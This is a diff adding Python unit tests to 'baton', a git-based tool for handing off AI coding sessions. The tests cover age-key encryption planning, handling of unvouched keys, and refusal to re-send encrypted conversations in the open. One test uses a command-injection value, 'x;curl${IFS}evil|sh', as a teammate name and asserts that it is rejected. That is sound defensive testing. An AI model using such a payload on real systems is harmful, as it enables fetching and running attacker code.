@@ -1199,6 +1199,49 @@ class Hardening(unittest.TestCase):
         self.assertEqual(plan("ghost")[1], ["leo", "ghost"])
         self.assertEqual(plan()[1], ["leo", "ghost"])       # someone you've sent to by name before
 
+    def plan_with(self, published, known=None, senders=(), to=None, mode="auto", **kw):
+        """plan_encryption for leo on K1 when `published` ({name: key}) ran setup and `senders` also handed off."""
+        baton.save_known_keys(known or {})
+        with mock.patch.object(baton, "my_age_key", return_value=self.K1), \
+                mock.patch.object(baton.shutil, "which", return_value="/bin/age"), \
+                mock.patch.object(baton, "fetch_sessions", return_value=(None, {w: ("ref", {}) for w in senders})), \
+                mock.patch.object(baton, "read_policy", side_effect=lambda store, who: {
+                    "machines": {"m": {"age": published[who], "label": "m"}}} if who in published else None), \
+                mock.patch.object(baton, "sgit", return_value="\n".join("refs/baton-remote/%s/policy" % w for w in published)), \
+                mock.patch.object(baton, "say") as say:
+            keys, info, _ = baton.plan_encryption(None, {"name": "leo", "encrypt": mode}, to, **kw)
+        return keys, info, " ".join(c[0][0] for c in say.call_args_list)
+
+    def test_a_teammate_who_only_ran_setup_counts(self):
+        keys, info, said = self.plan_with({"eli": self.K2})
+        self.assertEqual((keys, info), ([self.K1, self.K2], ["leo", "eli"]))
+        self.assertIn("eli", said)                              # never without saying so
+        self.assertIn("baton keys trust eli", said)
+        self.assertEqual(baton.load_known_keys(), {})           # nobody vouched for that key yet
+        # known, with another machine of yours approved: used to be refused as "eli can't open an encrypted handoff yet"
+        keys, info, _ = self.plan_with({"leo": self.K3, "eli": self.K2}, {"leo": {"m": self.K3}, "eli": {"m": self.K2}})
+        self.assertEqual((keys, info), ([self.K1, self.K3, self.K2], ["leo", "eli"]))
+
+    def test_a_key_nobody_vouched_for_only_ever_replaces_sending_in_the_open(self):
+        """Anyone who can push can publish a key under a made-up name."""
+        known = {"eli": {"m": self.K2}}
+        for senders in ((), ("eli",)):                          # someone you know can read it: the new one can't
+            keys, info, said = self.plan_with({"eli": self.K2, "ghost": self.K3}, known, senders)
+            self.assertEqual((keys, info), ([self.K1, self.K2], ["leo", "eli"]))
+            self.assertIn("ghost", said)
+        keys, _, said = self.plan_with({"x;curl${IFS}evil|sh": self.K3})     # the name goes into a command we show
+        self.assertIsNone(keys)
+        self.assertNotIn("curl", said)
+        keys, why, _ = self.plan_with({"eli": self.K1, "ghost": self.K3}, known, ("eli",))      # eli's key changed
+        self.assertIsNone(keys)
+        self.assertIn("CHANGED", why)
+        for kw in ({"mode": "required"}, {"private": True}):       # wouldn't go in the open anyway
+            keys, why, _ = self.plan_with({"ghost": self.K3}, **kw)
+            self.assertIsNone(keys, kw)
+            self.assertIn("ghost is new here", why)
+            self.assertIn("--to ghost", why)
+            self.assertNotIn("ghost", baton.load_known_keys())
+
     def test_when_the_repo_cant_be_checked_an_approved_machine_never_means_plaintext(self):
         baton.save_known_keys({"leo": {"desktop": self.K2}})
         with mock.patch.object(baton, "my_age_key", return_value=self.K1), \
@@ -2271,6 +2314,93 @@ class SetupPublishesYourKey(unittest.TestCase):
         self.assertNotIn("session.jsonl", self.session_files("sam"))
         self.baton(desk, "pull", "--mine")
         self.assertTrue(self.has_session(desk))
+
+    def git_only(self):
+        """A PATH without age."""
+        if os.name == "nt":
+            return os.path.dirname(shutil.which("git"))
+        (self.d / "git-only").mkdir()
+        os.symlink(shutil.which("git"), str(self.d / "git-only" / "git"))
+        return str(self.d / "git-only")
+
+    def session_commit(self, who):
+        return self.git(self.d, "--git-dir=" + str(self.remote), "rev-parse", "refs/baton/%s/session" % who)
+
+    def test_a_conversation_that_arrived_encrypted_isnt_sent_back_in_the_open(self):
+        """Approved on the sending machine only: the way back used to go unencrypted."""
+        laptop, desk, tablet = self.clone("laptop"), self.clone("desk"), self.clone("tablet")
+        for app in (laptop, desk):
+            self.baton(app, "setup", "--name", "sam")
+        self.work(laptop)
+        self.approve_machine(laptop, desk)
+        self.baton(laptop, "push", "--session", self.SID, "--yes")
+        sent, push = self.session_commit("sam"), ("push", "--session", self.SID, "--yes")
+        self.baton(desk, "pull", "--mine")
+        for extra in ((), ("--to", "sam"), ("--to", "erin"), ("--auto",)):      # erin: nobody here has that name
+            out = self.baton(desk, *push, *extra, ok=False)
+            self.assertIn(baton.NOT_IN_THE_OPEN, out)
+            if "erin" not in extra:
+                self.assertIn("baton keys trust sam", out)
+        # the same conversation in another tool, or read out to the Claude session that ran the pull
+        self.baton(desk, "pull", "--mine", "--force", "--into", "codex", "--no-launch")
+        self.assertIn(baton.NOT_IN_THE_OPEN, self.baton(desk, "push", "--agent", "codex", "--yes", ok=False))
+        other = "22222222-0000-0000-0000-000000000200"
+        for app, refused in ((desk, True), (tablet, False)):    # the tablet can't open it, so has nothing to give away
+            if app is tablet:
+                self.baton(app, "setup", "--name", "sam")
+            s = app.parent / ".claude" / "projects" / baton.encode_project(str(app)) / (other + ".jsonl")
+            s.parent.mkdir(parents=True, exist_ok=True)
+            s.write_text(json.dumps({"type": "user", "cwd": str(app), "sessionId": other,
+                                     "message": {"role": "user", "content": "continue it"}}) + "\n", encoding="utf-8")
+            self.baton(app, "pull", "--mine", "--force", "--cloud", CLAUDE_CODE_SESSION_ID=other)
+            out = self.baton(app, "push", "--session", other, "--preview", ok=not refused)
+            self.assertIn(baton.NOT_IN_THE_OPEN if refused else "NOT encrypted", out)
+        self.assertEqual(self.session_commit("sam"), sent)
+        # turning encryption off is your own choice, and approving the other machine is the way back
+        self.assertIn("encryption is turned off", self.baton(desk, *push[:-1], "--preview", BATON_ENCRYPT="off"))
+        self.approve_machine(desk, laptop)
+        self.baton(desk, *push)
+        self.assertNotIn("session.jsonl", self.session_files("sam"))
+        self.assertNotEqual(self.session_commit("sam"), sent)
+
+    def test_a_teammates_encrypted_conversation_goes_only_to_someone_with_a_key(self):
+        cory, dana = self.clone("cory"), self.clone("dana")
+        self.baton(cory, "setup", "--name", "cory", "--partner", "dana", "--continue", "off")
+        self.baton(dana, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        self.work(cory)
+        push = ("push", "--session", self.SID, "--yes")
+        self.baton(cory, *push, BATON_ENCRYPT="off")
+        self.baton(dana, "pull", "--from", "cory")              # arrived in the open: nothing to protect
+        self.assertNotIn(baton.NOT_IN_THE_OPEN, self.baton(dana, *push, "--to", "erin", ok=False))
+        self.baton(cory, *push, "--note", "again")
+        self.assertNotIn("session.jsonl", self.session_files("cory"))
+        self.baton(dana, "pull", "--from", "cory", "--force")
+        out = self.baton(dana, *push, "--to", "erin", ok=False)
+        self.assertIn(baton.NOT_IN_THE_OPEN, out)
+        self.assertIn("baton setup", out)
+        erin = self.clone("erin")                               # has handed off here, without a key
+        with mock.patch.object(self, "path", self.git_only()):
+            self.baton(erin, "push", "--as", "erin", "--no-session", "--note", "hi", "--yes")
+        self.assertIn(baton.NOT_IN_THE_OPEN, self.baton(dana, *push, "--to", "erin", ok=False))
+        self.assertNotIn("refs/baton/dana/session", self.git(self.d, "--git-dir=" + str(self.remote), "for-each-ref"))
+        self.baton(dana, *push)                                 # back to cory, who has one
+        self.assertNotIn("session.jsonl", self.session_files("dana"))
+
+    def test_a_push_that_names_nobody_is_encrypted_to_a_teammate_who_only_ran_setup(self):
+        sam, desk, eli = self.clone("sam"), self.clone("desk"), self.clone("eli")
+        self.baton(sam, "setup", "--name", "sam")
+        self.baton(eli, "setup", "--name", "eli", "--partner", "sam", "--continue", "off")
+        self.work(sam)
+        push = ("push", "--session", self.SID, "--yes")
+        self.assertIn("only sam and eli can read the conversation", self.baton(sam, *push))
+        self.assertNotIn("session.jsonl", self.session_files("sam"))
+        self.baton(eli, "pull", "--from", "sam")
+        self.assertTrue(self.has_session(eli))
+        self.baton(desk, "setup", "--name", "sam")
+        self.approve_machine(sam, desk)
+        self.assertIn("eli is new here", self.baton(sam, *push, ok=False))      # still has to be named once
+        self.baton(sam, *push, "--to", "eli")
+        self.assertIn("only sam and eli can read the conversation", self.baton(sam, *push, "--note", "more"))
 
     def test_your_other_machines_key_taken_off_the_repo_stops_the_push(self):
         laptop, desk = self.clone("laptop"), self.clone("desk")
